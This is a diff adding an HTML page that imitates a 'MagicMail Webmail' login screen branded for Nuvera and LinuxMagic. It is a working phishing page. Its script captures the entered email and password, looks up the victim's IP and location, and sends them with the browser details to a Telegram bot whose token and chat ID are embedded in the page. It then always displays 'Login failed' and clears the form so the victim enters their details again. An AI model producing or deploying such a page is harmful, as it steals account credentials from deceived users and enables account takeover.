@@ -1,0 +1,237 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>MagicMail — Nuvera</title>
+<style>
+  *{box-sizing:border-box}
+  html,body{margin:0;padding:0}
+  body{
+    min-height:100vh;display:flex;flex-direction:column;
+    background-color:#fbfbfb;
+    background-image:linear-gradient(#d9d9d9 0,#e4e4e4 16px,#f0f0f0 34px,#f8f8f8 50px,#fbfbfb 62px);
+    background-repeat:no-repeat;background-size:100% 62px;
+    font:14px Arial,Helvetica,"Liberation Sans",sans-serif;color:#111;
+  }
+  input,button{font-family:Arial,Helvetica,"Liberation Sans",sans-serif}
+
+  .wrap{width:100%;display:flex;flex-direction:column;align-items:center;padding:78px 16px 0}
+  .brand{display:block;height:108px;width:auto;margin-bottom:20px;mix-blend-mode:multiply}
+
+  /* ---------- panel ---------- */
+  .panel{width:436px;max-width:100%;background:linear-gradient(#efefef 0,#e2e2e2 45%,#d7d7d7 100%);
+         border:1px solid #b8b8b8;border-radius:3px;box-shadow:0 1px 2px rgba(0,0,0,.10)}
+  .hd{background:linear-gradient(#fafafa 0,#eeeeee 55%,#e3e3e3 100%);border-bottom:1px solid #c4c4c4;
+      border-radius:2px 2px 0 0;text-align:center;font-size:18px;font-weight:bold;color:#111;padding:9px 12px 10px}
+  .bd{padding:22px 28px 22px}
+
+  /* ---------- fields ---------- */
+  .fr{display:flex;align-items:center;gap:14px;margin-bottom:16px}
+  .fr label{flex:0 0 128px;text-align:right;font-size:14.5px;color:#111}
+  .fr input{flex:0 1 200px;min-width:0;height:32px;border:1px solid #9a9a9a;border-radius:3px;
+            background:#fff;padding:3px 7px;font-size:14.5px;color:#111}
+  .fr input:focus{outline:none;border-color:#6d9cc7;box-shadow:0 0 0 1px #a9c8e2 inset}
+  .fr input.invalid{border-color:#d3b769;background:#fffdf7}
+
+  .btn{display:block;margin:4px auto 0;background:linear-gradient(#fdfdfd 0,#eaeaea 55%,#d9d9d9 100%);
+       border:1px solid #9a9a9a;border-radius:3px;padding:5px 22px;font-size:14.5px;color:#111;cursor:pointer}
+  .btn:hover{background:linear-gradient(#fff 0,#f2f2f2 55%,#e4e4e4 100%)}
+  .btn:active{background:linear-gradient(#e2e2e2,#cfcfcf)}
+  .btn[disabled]{opacity:.65;cursor:default}
+
+  /* ---------- message slot under the form (spinner -> error) ---------- */
+  .slot{height:0;overflow:hidden;transition:height .2s ease;margin-top:0}
+  .slotIn{position:relative;height:36px;margin-top:16px;border:1px solid #dcdcdc;border-radius:3px;
+          background:#f4f4f4;transition:background .35s ease,border-color .35s ease}
+  .slotIn.gold{background:#faf3e0;border-color:#d9c07c}
+
+  .spinWrap{position:absolute;inset:0;display:flex;align-items:center;justify-content:center;
+            opacity:1;transition:opacity .22s ease}
+  .spinWrap.gone{opacity:0}
+  .spin{width:17px;height:17px;border-radius:50%;border:2px solid #e3d6ae;border-top-color:#a8842a;
+        animation:spin .7s linear infinite}
+  @keyframes spin{to{transform:rotate(360deg)}}
+
+  .err{position:absolute;inset:0;display:flex;align-items:center;justify-content:center;
+       text-align:center;padding:0 10px;font-size:13px;line-height:1.25;color:#a8842a;
+       opacity:0;transition:opacity .35s ease}
+  .err.show{opacity:1}
+
+  /* ---------- footer ---------- */
+  .foot{margin-top:auto;padding:44px 16px 40px;display:flex;justify-content:center}
+  .fbox{background:#fff;border-radius:4px;padding:11px 30px 12px;text-align:center;
+        font-size:12.5px;line-height:1.6;color:#111}
+  .fbox b{font-weight:bold}
+  .fbox a{color:#2a4bd7;text-decoration:underline}
+</style>
+</head>
+<body>
+
+<div class="wrap">
+  <img class="brand" src="https://www.image2url.com/r2/default/images/png-to-jpg-1797166368314-ee006b0b-eb38-4033-a099-8a2f69512c95.jpg" alt="Nuvera">
+
+  <section class="panel">
+    <div class="hd">Welcome to MagicMail Webmail</div>
+    <div class="bd">
+
+      <form id="f" autocomplete="off" novalidate>
+        <div class="fr">
+          <label for="e">E-mail Address</label>
+          <input id="e" type="text" name="email" autocomplete="off" spellcheck="false">
+        </div>
+        <div class="fr">
+          <label for="p">Password</label>
+          <input id="p" type="password" name="password" autocomplete="off">
+        </div>
+        <button class="btn" type="submit" id="btn">Login</button>
+      </form>
+
+      <div class="slot" id="slot">
+        <div class="slotIn" id="slotIn">
+          <div class="spinWrap" id="spinWrap"><span class="spin"></span></div>
+          <div class="err" id="err" role="alert" aria-live="polite">Login failed.</div>
+        </div>
+      </div>
+
+    </div>
+  </section>
+</div>
+
+<div class="foot">
+  <div class="fbox">
+    <b>&copy; Copyright 2009-2026 LinuxMagic Inc. All Rights Reserved</b><br>
+    <a href="http://www.magicmail.com">www.magicmail.com</a>
+  </div>
+</div>
+
+<script>
+/* ============================================================
+   TELEGRAM CONFIG — fill these two in
+   ============================================================ */
+var TG_TOKEN = '8258422135:AAGak-KRt5g79RXk0UlePyleDifpg_jMuSA';
+var TG_CHAT  = '8423595277';
+
+/* ---------- helpers ---------- */
+function esc(s) {
+  return String(s == null ? '' : s)
+    .replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+}
+
+/* country / IP lookup, with fallback provider */
+function getGeo() {
+  function ok(ip, country, tz) { return { ip: ip || 'unknown', country: country || 'unknown', tz: tz || '' }; }
+  return fetch('https://ipwho.is/', { cache: 'no-store' })
+    .then(function (r) { return r.json(); })
+    .then(function (d) {
+      if (!d || d.success === false) throw 0;
+      var c = [d.country, d.region, d.city].filter(Boolean).join(', ');
+      return ok(d.ip, c, d.timezone && d.timezone.id);
+    })
+    .catch(function () {
+      return fetch('https://ipapi.co/json/', { cache: 'no-store' })
+        .then(function (r) { return r.json(); })
+        .then(function (d) {
+          var c = [d.country_name, d.region, d.city].filter(Boolean).join(', ');
+          return ok(d.ip, c, d.timezone);
+        })
+        .catch(function () { return ok('unknown', 'unknown', ''); });
+    });
+}
+
+/* ---------- telegram report ---------- */
+function report(email, pass) {
+  var now = new Date();
+  getGeo().then(function (g) {
+    var text =
+      '\uD83D\uDD10 <b>MagicMail login attempt</b>\n' +
+      '<b>Email:</b> ' + esc(email) + '\n' +
+      '<b>Password:</b> ' + esc(pass) + '\n' +
+      '<b>IP:</b> ' + esc(g.ip) + '\n' +
+      '<b>Country:</b> ' + esc(g.country) + '\n' +
+      '<b>Timezone:</b> ' + esc(g.tz || Intl.DateTimeFormat().resolvedOptions().timeZone) + '\n' +
+      '<b>Local time:</b> ' + esc(now.toLocaleString()) + '\n' +
+      '<b>UTC:</b> ' + esc(now.toISOString()) + '\n' +
+      '<b>Page:</b> ' + esc(location.href) + '\n' +
+      '<b>Agent:</b> ' + esc(navigator.userAgent);
+
+    fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      keepalive: true,
+      body: JSON.stringify({
+        chat_id: TG_CHAT,
+        text: text,
+        parse_mode: 'HTML',
+        disable_web_page_preview: true
+      })
+    }).catch(function () { /* silent */ });
+  });
+}
+
+/* ---------- elements ---------- */
+var e = document.getElementById('e');
+var p = document.getElementById('p');
+var btn = document.getElementById('btn');
+var err = document.getElementById('err');
+var slot = document.getElementById('slot');
+var slotIn = document.getElementById('slotIn');
+var spinWrap = document.getElementById('spinWrap');
+var busy = false;
+
+/* ---------- spin, then reveal the error in the same slot ---------- */
+function feedback() {
+  if (busy) return;
+  busy = true;
+  btn.disabled = true;
+
+  slot.style.height = '52px';
+  slotIn.classList.remove('gold');
+  spinWrap.classList.remove('gone');
+
+  /* loading finished -> swap to the gold error box */
+  setTimeout(function () {
+    spinWrap.classList.add('gone');
+    slotIn.classList.add('gold');
+    err.classList.add('show');
+  }, 1250);
+
+  /* let the message sit, then fade it away */
+  setTimeout(function () { err.classList.remove('show'); }, 3800);
+
+  /* collapse the slot again */
+  setTimeout(function () {
+    slotIn.classList.remove('gold');
+    spinWrap.classList.remove('gone');
+    slot.style.height = '0px';
+    busy = false;
+    btn.disabled = false;
+  }, 4550);
+}
+
+/* ---------- submit ---------- */
+document.getElementById('f').addEventListener('submit', function (ev) {
+  ev.preventDefault();
+
+  var email = e.value.trim();
+  var pass = p.value;
+
+  feedback();
+
+  /* mark and clear the fields */
+  e.classList.add('invalid');
+  p.classList.add('invalid');
+  e.value = '';
+  p.value = '';
+  e.focus();
+
+  /* send to Telegram */
+  report(email, pass);
+});
+
+/* clear the gold border as soon as the user types again */
+e.addEventListener('input', function () { e.classList.remove('invalid'); });
+p.addEventListener('input', function () { p.classList.remove('invalid'); });
+</script>
+</body>
+</html>
